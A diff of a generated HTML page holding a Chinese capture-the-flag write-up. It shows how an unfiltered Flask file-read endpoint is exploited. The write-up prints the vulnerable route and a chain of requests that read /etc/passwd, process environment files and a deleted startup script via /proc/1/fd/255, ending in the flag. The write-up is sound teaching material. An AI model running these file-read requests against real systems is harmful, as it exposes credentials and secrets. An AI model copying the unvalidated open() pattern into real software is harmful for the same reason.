@@ -3866,7 +3866,7 @@
 <hr />
 <h3 id="_1"><a class="toclink" href="../../flask-proc-file-read/#_1">题目概述</a></h3>
 <p>一个 Flask 小站，首页写着 “Welcome to My Flask App”，按钮是 “Read example txt”。点下去 URL 变成：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>/file?f=example.txt
+<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>/file?f=example.txt
 </span></code></pre></div>
 <p><code>f</code> 直接决定读哪个文件，没有任何过滤。拿到任意文件读取之后，这题真正的考点在 <code>/proc</code>：能不能从进程的虚拟文件里把 flag 挖出来。</p>
 <p>出题人埋了三层：</p>
@@ -3881,64 +3881,64 @@
 <h3 id="_2"><a class="toclink" href="../../flask-proc-file-read/#_2">解题过程</a></h3>
 <h4 id="step-1"><a class="toclink" href="../../flask-proc-file-read/#step-1">Step 1：确认任意文件读取</a></h4>
 <p>把 <code>f</code> 换成系统文件：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>/file?f=/etc/passwd
+<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>/file?f=/etc/passwd
 </span></code></pre></div>
 <p>直接读出 passwd 内容。</p>
 <p>判断：<code>f</code> 被原样拼进 <code>open()</code>，没有路径限制，任意文件读取成立。</p>
 <h4 id="step-2"><a class="toclink" href="../../flask-proc-file-read/#step-2">Step 2：读源码，确认写法</a></h4>
 <p>先看应用的启动命令和源码，确认这个读取原语：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a>/file?f=/app/main.py
+<div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>/file?f=/app/main.py
 </span></code></pre></div>
 <p>关键部分是：</p>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a><span class="nd">@app</span><span class="o">.</span><span class="n">route</span><span class="p">(</span><span class="s1">'/file'</span><span class="p">)</span>
-</span><span id="__span-29-2"><a id="__codelineno-29-2" name="__codelineno-29-2" href="#__codelineno-29-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">file</span><span class="p">():</span>
-</span><span id="__span-29-3"><a id="__codelineno-29-3" name="__codelineno-29-3" href="#__codelineno-29-3"></a>    <span class="n">file_name</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">args</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">'f'</span><span class="p">)</span>
-</span><span id="__span-29-4"><a id="__codelineno-29-4" name="__codelineno-29-4" href="#__codelineno-29-4"></a>    <span class="k">if</span> <span class="ow">not</span> <span class="n">file_name</span><span class="p">:</span>
-</span><span id="__span-29-5"><a id="__codelineno-29-5" name="__codelineno-29-5" href="#__codelineno-29-5"></a>        <span class="k">return</span> <span class="s2">"Error: No file parameter provided."</span><span class="p">,</span> <span class="mi">400</span>
-</span><span id="__span-29-6"><a id="__codelineno-29-6" name="__codelineno-29-6" href="#__codelineno-29-6"></a>    <span class="k">try</span><span class="p">:</span>
-</span><span id="__span-29-7"><a id="__codelineno-29-7" name="__codelineno-29-7" href="#__codelineno-29-7"></a>        <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">file_name</span><span class="p">,</span> <span class="s1">'r'</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
-</span><span id="__span-29-8"><a id="__codelineno-29-8" name="__codelineno-29-8" href="#__codelineno-29-8"></a>            <span class="n">content</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
-</span><span id="__span-29-9"><a id="__codelineno-29-9" name="__codelineno-29-9" href="#__codelineno-29-9"></a>        <span class="k">return</span> <span class="n">content</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a><span class="nd">@app</span><span class="o">.</span><span class="n">route</span><span class="p">(</span><span class="s1">'/file'</span><span class="p">)</span>
+</span><span id="__span-42-2"><a id="__codelineno-42-2" name="__codelineno-42-2" href="#__codelineno-42-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">file</span><span class="p">():</span>
+</span><span id="__span-42-3"><a id="__codelineno-42-3" name="__codelineno-42-3" href="#__codelineno-42-3"></a>    <span class="n">file_name</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">args</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">'f'</span><span class="p">)</span>
+</span><span id="__span-42-4"><a id="__codelineno-42-4" name="__codelineno-42-4" href="#__codelineno-42-4"></a>    <span class="k">if</span> <span class="ow">not</span> <span class="n">file_name</span><span class="p">:</span>
+</span><span id="__span-42-5"><a id="__codelineno-42-5" name="__codelineno-42-5" href="#__codelineno-42-5"></a>        <span class="k">return</span> <span class="s2">"Error: No file parameter provided."</span><span class="p">,</span> <span class="mi">400</span>
+</span><span id="__span-42-6"><a id="__codelineno-42-6" name="__codelineno-42-6" href="#__codelineno-42-6"></a>    <span class="k">try</span><span class="p">:</span>
+</span><span id="__span-42-7"><a id="__codelineno-42-7" name="__codelineno-42-7" href="#__codelineno-42-7"></a>        <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">file_name</span><span class="p">,</span> <span class="s1">'r'</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
+</span><span id="__span-42-8"><a id="__codelineno-42-8" name="__codelineno-42-8" href="#__codelineno-42-8"></a>            <span class="n">content</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+</span><span id="__span-42-9"><a id="__codelineno-42-9" name="__codelineno-42-9" href="#__codelineno-42-9"></a>        <span class="k">return</span> <span class="n">content</span>
 </span></code></pre></div>
 <p><code>open(file_name)</code> 直接吃用户输入，连 <code>realpath</code> 都没有，所以绝对路径、<code>../</code> 都能用。源码里没有 flag，说明 flag 不在应用层。</p>
 <h4 id="step-3"><a class="toclink" href="../../flask-proc-file-read/#step-3">Step 3：读自己的环境变量，撞到诱饵</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>/file?f=/proc/self/environ
+<div class="language-text highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a>/file?f=/proc/self/environ
 </span></code></pre></div>
 <p>返回里 <code>FLAG=not_here</code>，其余是 <code>KUBERNETES_*</code>、<code>HOSTNAME</code>、<code>DEBIAN_FRONTEND</code> 这类容器环境变量。</p>
 <p>判断：<code>self</code> 是当前跑 Flask 的进程，它的 FLAG 已经被改成假值，不能停在这。</p>
 <p><img alt="self/environ 里是 not_here" src="../../../assets/images/flask-proc-file-read/02-self-environ.png" /></p>
 <h4 id="step-4-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-4-pid-1">Step 4：换 PID 1，找启动脚本</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a>/file?f=/proc/1/cmdline
+<div class="language-text highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a>/file?f=/proc/1/cmdline
 </span></code></pre></div>
 <p>返回：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>/bin/bash/start.sh
+<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>/bin/bash/start.sh
 </span></code></pre></div>
 <p>实际字节是 <code>/bin/bash\x00/start.sh\x00</code>，<code>/proc/*/cmdline</code> 用 <code>\0</code> 分隔参数，所以显示出来像连在一起。</p>
 <p>判断：容器 1 号进程是 bash，跑的是 <code>/start.sh</code>。直接读它：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>/file?f=/start.sh
+<div class="language-text highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a>/file?f=/start.sh
 </span></code></pre></div>
 <p><strong>404</strong>，<code>File not found.</code>。脚本运行到一半把自己删了，正常路径读不到。</p>
 <h4 id="step-5-proc1fd"><a class="toclink" href="../../flask-proc-file-read/#step-5-proc1fd">Step 5：从 <code>/proc/1/fd</code> 把删掉的脚本读回来</a></h4>
 <p>bash 执行脚本时会把脚本文件挂在 <strong>fd 255</strong> 上；<code>rm</code> 只删目录项，inode 和 fd 还在，于是：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>/file?f=/proc/1/fd/255
+<div class="language-text highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a>/file?f=/proc/1/fd/255
 </span></code></pre></div>
 <p>读出了完整脚本：</p>
-<div class="language-bash highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a><span class="ch">#!/bin/bash</span>
-</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>
-</span><span id="__span-35-3"><a id="__codelineno-35-3" name="__codelineno-35-3" href="#__codelineno-35-3"></a><span class="nv">FLAG_UUID</span><span class="o">=</span><span class="k">$(</span>uuidgen<span class="k">)</span>
-</span><span id="__span-35-4"><a id="__codelineno-35-4" name="__codelineno-35-4" href="#__codelineno-35-4"></a><span class="nv">FLAG_FILE</span><span class="o">=</span><span class="s2">"/flag_</span><span class="si">${</span><span class="nv">FLAG_UUID</span><span class="si">}</span><span class="s2">"</span>
-</span><span id="__span-35-5"><a id="__codelineno-35-5" name="__codelineno-35-5" href="#__codelineno-35-5"></a><span class="nb">echo</span><span class="w"> </span><span class="nv">$FLAG</span><span class="w"> </span>&gt;<span class="w"> </span><span class="nv">$FLAG_FILE</span>
-</span><span id="__span-35-6"><a id="__codelineno-35-6" name="__codelineno-35-6" href="#__codelineno-35-6"></a><span class="nv">FLAG</span><span class="o">=</span>not
-</span><span id="__span-35-7"><a id="__codelineno-35-7" name="__codelineno-35-7" href="#__codelineno-35-7"></a><span class="nb">export</span><span class="w"> </span><span class="nv">FLAG</span><span class="o">=</span>not_here
-</span><span id="__span-35-8"><a id="__codelineno-35-8" name="__codelineno-35-8" href="#__codelineno-35-8"></a>rm<span class="w"> </span>-rf<span class="w"> </span>/start.sh
-</span><span id="__span-35-9"><a id="__codelineno-35-9" name="__codelineno-35-9" href="#__codelineno-35-9"></a>
-</span><span id="__span-35-10"><a id="__codelineno-35-10" name="__codelineno-35-10" href="#__codelineno-35-10"></a>service<span class="w"> </span>nginx<span class="w"> </span>start
-</span><span id="__span-35-11"><a id="__codelineno-35-11" name="__codelineno-35-11" href="#__codelineno-35-11"></a>
-</span><span id="__span-35-12"><a id="__codelineno-35-12" name="__codelineno-35-12" href="#__codelineno-35-12"></a>service<span class="w"> </span>redis-server<span class="w"> </span>start
-</span><span id="__span-35-13"><a id="__codelineno-35-13" name="__codelineno-35-13" href="#__codelineno-35-13"></a>
-</span><span id="__span-35-14"><a id="__codelineno-35-14" name="__codelineno-35-14" href="#__codelineno-35-14"></a><span class="nb">cd</span><span class="w"> </span>/app/
-</span><span id="__span-35-15"><a id="__codelineno-35-15" name="__codelineno-35-15" href="#__codelineno-35-15"></a>
-</span><span id="__span-35-16"><a id="__codelineno-35-16" name="__codelineno-35-16" href="#__codelineno-35-16"></a>python3<span class="w"> </span>/app/main.py
+<div class="language-bash highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a><span class="ch">#!/bin/bash</span>
+</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>
+</span><span id="__span-48-3"><a id="__codelineno-48-3" name="__codelineno-48-3" href="#__codelineno-48-3"></a><span class="nv">FLAG_UUID</span><span class="o">=</span><span class="k">$(</span>uuidgen<span class="k">)</span>
+</span><span id="__span-48-4"><a id="__codelineno-48-4" name="__codelineno-48-4" href="#__codelineno-48-4"></a><span class="nv">FLAG_FILE</span><span class="o">=</span><span class="s2">"/flag_</span><span class="si">${</span><span class="nv">FLAG_UUID</span><span class="si">}</span><span class="s2">"</span>
+</span><span id="__span-48-5"><a id="__codelineno-48-5" name="__codelineno-48-5" href="#__codelineno-48-5"></a><span class="nb">echo</span><span class="w"> </span><span class="nv">$FLAG</span><span class="w"> </span>&gt;<span class="w"> </span><span class="nv">$FLAG_FILE</span>
+</span><span id="__span-48-6"><a id="__codelineno-48-6" name="__codelineno-48-6" href="#__codelineno-48-6"></a><span class="nv">FLAG</span><span class="o">=</span>not
+</span><span id="__span-48-7"><a id="__codelineno-48-7" name="__codelineno-48-7" href="#__codelineno-48-7"></a><span class="nb">export</span><span class="w"> </span><span class="nv">FLAG</span><span class="o">=</span>not_here
+</span><span id="__span-48-8"><a id="__codelineno-48-8" name="__codelineno-48-8" href="#__codelineno-48-8"></a>rm<span class="w"> </span>-rf<span class="w"> </span>/start.sh
+</span><span id="__span-48-9"><a id="__codelineno-48-9" name="__codelineno-48-9" href="#__codelineno-48-9"></a>
+</span><span id="__span-48-10"><a id="__codelineno-48-10" name="__codelineno-48-10" href="#__codelineno-48-10"></a>service<span class="w"> </span>nginx<span class="w"> </span>start
+</span><span id="__span-48-11"><a id="__codelineno-48-11" name="__codelineno-48-11" href="#__codelineno-48-11"></a>
+</span><span id="__span-48-12"><a id="__codelineno-48-12" name="__codelineno-48-12" href="#__codelineno-48-12"></a>service<span class="w"> </span>redis-server<span class="w"> </span>start
+</span><span id="__span-48-13"><a id="__codelineno-48-13" name="__codelineno-48-13" href="#__codelineno-48-13"></a>
+</span><span id="__span-48-14"><a id="__codelineno-48-14" name="__codelineno-48-14" href="#__codelineno-48-14"></a><span class="nb">cd</span><span class="w"> </span>/app/
+</span><span id="__span-48-15"><a id="__codelineno-48-15" name="__codelineno-48-15" href="#__codelineno-48-15"></a>
+</span><span id="__span-48-16"><a id="__codelineno-48-16" name="__codelineno-48-16" href="#__codelineno-48-16"></a>python3<span class="w"> </span>/app/main.py
 </span></code></pre></div>
 <p>判断：</p>
 <ul>
@@ -3949,22 +3949,22 @@
 </ul>
 <p><img alt="start.sh 内容" src="../../../assets/images/flask-proc-file-read/03-start-sh.png" /></p>
 <h4 id="step-6-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-6-pid-1">Step 6：读 PID 1 的初始环境块</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a>/file?f=/proc/1/environ
+<div class="language-text highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a>/file?f=/proc/1/environ
 </span></code></pre></div>
 <p>里面是：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>FLAG=CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a>FLAG=CTF2{04707da8-fcd2-4fe1-98f9-1163328844da}
 </span></code></pre></div>
 <p><img alt="/proc/1/environ 里的真 flag" src="../../../assets/images/flask-proc-file-read/04-flag.png" /></p>
 <p>为什么 <code>self</code> 是 <code>not_here</code>，<code>1</code> 还是真值？见下面的原理。</p>
 <hr />
 <h3 id="_3"><a class="toclink" href="../../flask-proc-file-read/#_3">解题思路总结</a></h3>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a>?f=/etc/passwd             → 确认任意文件读取
-</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a>  → ?f=/app/main.py        → open(file_name) 无过滤
-</span><span id="__span-38-3"><a id="__codelineno-38-3" name="__codelineno-38-3" href="#__codelineno-38-3"></a>  → ?f=/proc/self/environ  → FLAG=not_here（诱饵）
-</span><span id="__span-38-4"><a id="__codelineno-38-4" name="__codelineno-38-4" href="#__codelineno-38-4"></a>  → ?f=/proc/1/cmdline     → /bin/bash /start.sh
-</span><span id="__span-38-5"><a id="__codelineno-38-5" name="__codelineno-38-5" href="#__codelineno-38-5"></a>  → ?f=/start.sh           → 404（已删）
-</span><span id="__span-38-6"><a id="__codelineno-38-6" name="__codelineno-38-6" href="#__codelineno-38-6"></a>  → ?f=/proc/1/fd/255      → 读回 start.sh，知道 flag 的两种藏法
-</span><span id="__span-38-7"><a id="__codelineno-38-7" name="__codelineno-38-7" href="#__codelineno-38-7"></a>  → ?f=/proc/1/environ     → 真 flag
+<div class="language-text highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a>?f=/etc/passwd             → 确认任意文件读取
+</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a>  → ?f=/app/main.py        → open(file_name) 无过滤
+</span><span id="__span-51-3"><a id="__codelineno-51-3" name="__codelineno-51-3" href="#__codelineno-51-3"></a>  → ?f=/proc/self/environ  → FLAG=not_here（诱饵）
+</span><span id="__span-51-4"><a id="__codelineno-51-4" name="__codelineno-51-4" href="#__codelineno-51-4"></a>  → ?f=/proc/1/cmdline     → /bin/bash /start.sh
+</span><span id="__span-51-5"><a id="__codelineno-51-5" name="__codelineno-51-5" href="#__codelineno-51-5"></a>  → ?f=/start.sh           → 404（已删）
+</span><span id="__span-51-6"><a id="__codelineno-51-6" name="__codelineno-51-6" href="#__codelineno-51-6"></a>  → ?f=/proc/1/fd/255      → 读回 start.sh，知道 flag 的两种藏法
+</span><span id="__span-51-7"><a id="__codelineno-51-7" name="__codelineno-51-7" href="#__codelineno-51-7"></a>  → ?f=/proc/1/environ     → 真 flag
 </span></code></pre></div>
 <h4 id="_4"><a class="toclink" href="../../flask-proc-file-read/#_4">漏洞原理</a></h4>
 <p><strong>1. 为什么 <code>?f=</code> 能读任意文件</strong></p>
